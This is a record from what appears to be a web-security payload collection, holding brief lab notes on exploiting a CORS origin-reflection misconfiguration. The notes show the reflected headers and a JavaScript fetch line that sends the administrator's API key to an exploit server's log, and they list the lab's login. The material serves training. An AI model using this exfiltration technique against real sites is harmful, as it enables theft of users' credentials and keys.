@@ -1,0 +1,44 @@
+id: wsa/cors/lab-01/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Cors
+tags:
+- wsa
+- cors
+source_repo: Web-Security-Academy-Series
+source_path: cors/lab-01/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/cors/lab-01/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 53239eea279520d7178dbdcdd7e3e6f1d0bebf35893f19e5a4c703d75fbd7dde
+ingest_hash: 5a1c4b7400ac8afb5d75dd90e7d3579c9973474c05ff2a204fc87127e723182b
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #1 - CORS vulnerability with basic origin reflection
+
+  Target Goal - exploit the CORS misconfiguration to retrieve the administrator's API key
+
+  Creds - wiener:peter
+
+  Analysis:
+
+  Testing for CORS misconfigurations:
+   The server blindly reflects the `Origin` header value from the client without validating it, granting permission to any domain.
+
+  So, manually add the Origin header, and set it's val to any url.
+
+  Request:
+  Add the origin headder
+  Origin: https://randosite.xyz
+
+  And the response demonstrates this
+  Access-Control-Allow-Origin: https://randosite.xyz
+  Access-Control-Allow-Credentials: true
+
+  Then send the HTML exploit via the exploit server
+  contains the js `fetch("/log?key=" + xhr.responseText);`
+
+  This will grab the admin's API key
+  Submit that, and lab is solved.
